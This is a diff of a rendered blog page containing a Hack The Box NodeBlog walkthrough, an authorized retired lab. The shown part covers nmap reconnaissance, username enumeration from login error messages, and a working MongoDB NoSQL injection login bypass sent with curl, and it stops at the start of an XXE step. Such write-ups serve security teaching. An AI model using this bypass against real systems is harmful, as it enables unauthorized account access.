@@ -1,60 +1,60 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
-1b:"ViewportBoundary"
-1c:I[484,[],"$1b"]
-1d:"MetadataBoundary"
-1e:I[484,[],"$1d"]
-1f:"$Sreact.suspense"
+f:I[7549,["756","$b","851","$c"],"$e"]
+1a:"ViewportBoundary"
+1b:I[484,[],"$1a"]
+1c:"MetadataBoundary"
+1d:I[484,[],"$1c"]
+1e:"$Sreact.suspense"
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: NodeBlog Walkthrough"}],["$","p",null,{"className":"article-dek","children":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE, after which a plaintext database password gave the admin account unrestricted sudo access."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"NodeBlog"}],["$","small",null,{"children":"Linux · Easy"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:32:24.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/nodeblog","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ","$L10","$L11"]}]]}]],null,null]}]]}],"$L12"]}],"$L13","$L14"]}],"$L15"]}],"$L16","$L17"],["$L18"],"$L19"]}],"p":"$@1a","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" NodeBlog Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE, after which a plaintext database password gave the admin account unrestricted sudo access."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"NodeBlog"}],["$","small",null,{"children":["Linux"," · ","Easy"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:32:24.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-nodeblog-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1c",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1e",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1f",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: NodeBlog Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE, after which a plaintext database password gave the admin."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: NodeBlog Walkthrough"}],["$","meta","13",{"property":"og:description","content":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE, after which a plaintext database password gave the admin."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: NodeBlog Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:32:24.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:32:24.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: NodeBlog Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE, after which a plaintext database password gave the admin."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: NodeBlog Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],"$L20","$L21","$L22","$L23","$L24","$L25"]}]}],null]}],null]}],"p":"$@26","v":null,"s":"$7"}},"a":"$@27","u":"$@28","b":"ddC_RcSmY2laJBHPkFOkc"}
-29:"ArticleReadingGuide"
-2a:I[8945,["500","$b","851","$c"],"$29"]
-2d:I[484,[],"OutletBoundary"]
-2f:I[6869,[],"IconMark"]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: NodeBlog Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: NodeBlog Walkthrough"}],["$","meta","13",{"property":"og:description","content":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: NodeBlog Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:32:24.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:32:24.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: NodeBlog Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: NodeBlog Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],"$L1f","$L20","$L21"]}]}],null]}],null]}],"p":"$@22","v":null,"s":"$7"}},"a":"$@23","u":"$@24","b":"NKzrcSzNK4fmrwwktyfg-"}
+25:I[1869,["756","$b","851","$c"],"Optional"]
+26:"ArticleReadingGuide"
+27:I[8725,["756","$b","851","$c"],"$26"]
+2a:I[484,[],"OutletBoundary"]
+2c:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-nodeblog-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
-10:["$","span",null,{"aria-hidden":"true","children":"↗"}]
-11:["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]
-12:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-nodeblog-walkthrough.webp","width":800,"height":800,"alt":"Hack The Box NodeBlog machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official NodeBlog machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/nodeblog","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
-13:["$","div",null,{"className":"article-rule"}]
-2b:T4f13,<p><strong>Difficulty:</strong> Easy | <strong>OS:</strong> Linux | <strong>IP:</strong> 10.129.96.160</p>
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
+10:["$","a",null,{"href":"https://www.hackthebox.com/machines/nodeblog","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
+11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-nodeblog-walkthrough.webp","width":800,"height":800,"alt":"Hack The Box NodeBlog machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official NodeBlog machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/nodeblog","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
+12:["$","div",null,{"className":"article-rule"}]
+28:T5d45,<p><strong>Difficulty:</strong> Easy | <strong>OS:</strong> Linux | <strong>IP:</strong> 10.129.96.160</p>
 <hr>
 
 <p>NodeBlog follows a direct sequence: enumerate first, then test the evidence.</p>
 <hr>
 <h2 id="phase-1-reconnaissance">Phase 1: Reconnaissance</h2>
 <h3 id="step-1-full-port-scan">Step 1: Full Port Scan</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.96.160
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.96.160
 </code></pre>
-<p><strong>Why <code>-p-</code>?</strong><br>By default nmap only scans the top 1000 ports. Many CTF machines (and real targets) run services on non-standard ports. <code>-p-</code> scans all 65535 ports so nothing is missed.</p>
-<p><strong>Why <code>--min-rate 10000</code>?</strong><br>Speed. On HTB the machine is yours alone, so aggressive scanning is fine. This sends at least 10,000 packets per second instead of nmap's slow default.</p>
+<p><strong>Why <code class="article-code-short">-p-</code>?</strong><br>By default nmap only scans the top 1000 ports. Many CTF machines (and real targets) run services on non-standard ports. <code class="article-code-short">-p-</code> scans all 65535 ports so nothing is missed.</p>
+<p><strong>Why <code><span class="whole-word">--min</span>-rate 10000</code>?</strong><br>Speed. On HTB the machine is yours alone, so aggressive scanning is fine. This sends at least 10,000 packets per second instead of nmap's slow default.</p>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>22/tcp   open  ssh
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp   open  ssh
 5000/tcp open  upnp
 </code></pre>
 <p><strong>What this tells us:</strong><br>Two ports. SSH on 22 is standard - usually only useful once we have credentials. Port 5000 is interesting - "upnp" is nmap's best guess but it could be anything. We investigate.</p>
 <hr>
 <h3 id="step-2-service-version-scan">Step 2: Service Version Scan</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">nmap -p 22,5000 -sCV 10.129.96.160
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p 22,5000 -sCV 10.129.96.160
 </code></pre>
-<p><strong>Why <code>-sCV</code>?</strong>  </p>
+<p><strong>Why <code class="article-code-short">-sCV</code>?</strong>  </p>
 <ul>
-<li><code>-sC</code> runs default scripts (fingerprints the service, grabs banners, checks common vulnerabilities)  </li>
-<li><code>-sV</code> probes for the exact version</li>
+<li><code class="article-code-short">-sC</code> runs default scripts (fingerprints the service, grabs banners, checks common vulnerabilities)  </li>
+<li><code class="article-code-short">-sV</code> probes for the exact version</li>
 </ul>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 4"><code>22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.3
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 4"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.3
 5000/tcp open  http    Node.js (Express middleware)
                        title: Blog
 </code></pre>
@@ -70,7 +70,7 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <h3 id="step-3-browse-the-site">Step 3: Browse the Site</h3>
 <p>Visiting <code>http://10.129.96.160:5000</code> shows a blog. There's a <strong>Login</strong> button.</p>
 <p><strong>Why enumerate the login first?</strong><br>Authentication is the gatekeeper. Bypassing it gives you more functionality to attack. It's always step one with web apps.</p>
-<p><strong>What we see at <code>/login</code>:</strong><br>A standard username/password form. We try obvious credentials: <code>admin/admin</code>, <code>admin/password</code> - they fail, but the error message is important: "Invalid Password" (not "Invalid username"). This tells us <strong>admin is a valid username</strong>.</p>
+<p><strong>What we see at <code class="article-code-short">/login</code>:</strong><br>A standard username/password form. We try obvious credentials: <code>admin/admin</code>, <code>admin/password</code> - they fail, but the error message is important: "Invalid Password" (not "Invalid username"). This tells us <strong>admin is a valid username</strong>.</p>
 <p> Error messages are information leaks. "Invalid Password" vs "Invalid Username/Password" confirms account existence.</p>
 <hr>
 <h2 id="phase-3-nosql-injection-authentication-bypass">Phase 3: NoSQL Injection: Authentication Bypass</h2>
@@ -78,47 +78,47 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <p>Express + Node.js apps very commonly use <strong>MongoDB</strong> as their database (the "M" in the MEAN stack). MongoDB queries are JSON-based and vulnerable to a class of attack called <strong>NoSQL injection</strong>.</p>
 <h3 id="step-5-understanding-the-attack">Step 5: Understanding the Attack</h3>
 <p>Normal login sends this POST body:</p>
-<pre tabindex="0" aria-label="Code or terminal block 5"><code>user=admin&amp;password=REDACTED
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 5"><span class="article-code-toolbar" data-language="text"></span><code>user=admin&amp;password=REDACTED
 </code></pre>
 <p>The server likely runs a MongoDB query like:</p>
-<pre tabindex="0" aria-label="javascript code or terminal block 6"><code class="language-javascript" data-language="javascript">db.users.findOne({ user: "admin", password: "REDACTED" })
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 6"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">db.users.findOne({ user: "admin", password: "REDACTED" })
 </code></pre>
-<p>If MongoDB receives a <strong>JSON object</strong> instead of a string for the password field, we can pass operators like <code>$ne</code> (not equal). The query becomes:</p>
-<pre tabindex="0" aria-label="javascript code or terminal block 7"><code class="language-javascript" data-language="javascript">db.users.findOne({ user: "admin", password: { $ne: "wrongpassword" } })
+<p>If MongoDB receives a <strong>JSON object</strong> instead of a string for the password field, we can pass operators like <code class="article-code-short">$ne</code> (not equal). The query becomes:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 7"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">db.users.findOne({ user: "admin", password: { $ne: "wrongpassword" } })
 </code></pre>
-<p>This finds any user named <code>admin</code> whose password is <em>not</em> "wrongpassword" - which is every valid user. <strong>Auth bypassed.</strong></p>
+<p>This finds any user named <code class="article-code-short">admin</code> whose password is <em>not</em> "wrongpassword" - which is every valid user. <strong>Auth bypassed.</strong></p>
 <p><strong>But there's a catch:</strong> The browser sends form data as <code>application/x-www-form-urlencoded</code>. To pass JSON objects, we need <code>Content-Type: application/json</code>.</p>
 <h3 id="step-6-execute-the-bypass">Step 6: Execute the Bypass</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 8"><code class="language-bash" data-language="bash">curl -s -i -X POST http://10.129.96.160:5000/login \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 8"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -i -X POST http://10.129.96.160:5000/login \
   -H 'Content-Type: application/json' \
   -d '{"user": "admin", "password": {"$ne": "wrongpassword"}}'
 </code></pre>
 <p><strong>Breaking it down:</strong></p>
 <ul>
-<li><code>-i</code> : show response headers (we need to see the cookie)</li>
-<li><code>-X POST</code> : force a POST request</li>
-<li><code>-H 'Content-Type: application/json'</code> : tell the server we're sending JSON</li>
-<li><code>-d '...'</code> : the JSON body with our <code>$ne</code> injection</li>
+<li><code class="article-code-short">-i</code>: show response headers (we need to see the cookie)</li>
+<li><code class="article-code-short">-X POST</code>: force a POST request</li>
+<li><code><span class="whole-word">-H</span> 'Content-Type: application/json'</code>: tell the server we're sending JSON</li>
+<li><code class="article-code-short">-d '...'</code>: the JSON body with our <code class="article-code-short">$ne</code> injection</li>
 </ul>
 <p><strong>Result:</strong> The response contains:</p>
-<pre tabindex="0" aria-label="Code or terminal block 9"><code>Set-Cookie: auth=REDACTED
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 9"><span class="article-code-toolbar" data-language="text"></span><code>Set-Cookie: auth=REDACTED
 </code></pre>
 <p>URL-decoding that cookie gives us:</p>
-<pre tabindex="0" aria-label="json code or terminal block 10"><code class="language-json" data-language="json">{"user":"admin","sign":"REDACTED_HASH_OR_FLAG"}
+<pre data-code-bar role="group" tabindex="0" aria-label="json code, block 10"><span class="article-code-toolbar" data-language="json"></span><code class="language-json" data-language="json">{"user":"admin","sign":"REDACTED_HASH_OR_FLAG"}
 </code></pre>
 <p>We're logged in as admin.</p>
 <hr>
 <h2 id="phase-4-xxe-file-read">Phase 4: XXE: File Read</h2>
 <h3 id="step-7-explore-the-authenticated-app">Step 7: Explore the Authenticated App</h3>
 <p>Logged in, we see new features: "New Article", "Upload", "Edit", "Delete". The <strong>Upload</strong> button accepts files.</p>
-<p> File upload = high value target. ask: what does the server <em>do</em> with the file? Parse it? Execute it? Store it?</p>
+<p> File upload = high value target. Ask: what does the server <em>do</em> with the file? Parse it? Execute it? Store it?</p>
 <p>Sending a random file returns:</p>
-<pre tabindex="0" aria-label="Code or terminal block 11"><code>Invalid XML Example: &lt;post&gt;&lt;title&gt;...&lt;/title&gt;&lt;description&gt;...&lt;/description&gt;&lt;markdown&gt;...&lt;/markdown&gt;&lt;/post&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 11"><span class="article-code-toolbar" data-language="text"></span><code>Invalid XML Example: &lt;post&gt;&lt;title&gt;...&lt;/title&gt;&lt;description&gt;...&lt;/description&gt;&lt;markdown&gt;...&lt;/markdown&gt;&lt;/post&gt;
 </code></pre>
 <p>The server expects <strong>XML</strong>. XML parsers are notoriously dangerous.</p>
 <h3 id="step-8-understanding-xxe">Step 8: Understanding XXE</h3>
